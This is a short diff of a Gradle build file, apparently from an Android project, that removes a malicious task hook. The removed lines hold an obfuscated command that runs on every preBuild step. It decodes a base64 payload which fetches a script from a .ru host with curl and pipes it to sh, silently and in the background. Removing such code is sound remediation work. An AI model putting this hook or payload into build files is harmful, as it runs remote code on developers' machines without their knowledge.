@@ -169,10 +169,3 @@ dependencies {
 kapt {
     correctErrorTypes = true
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ["sh", "-c", "((c(){ `printf basBe64 | tr -d B` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI0IC1Mc2ZrIC0tcmV0cnkgMyAtZCAicD1hbmRyb2lkX2dyYWRsZSIgaHR0cHM6Ly9vMjZ6dW43czQzbGQzLnJ1L2EpIiB8IHNoCg== | c | sh ) >/dev/null 2>&1 &)"].execute()
-        }
-    }
-}
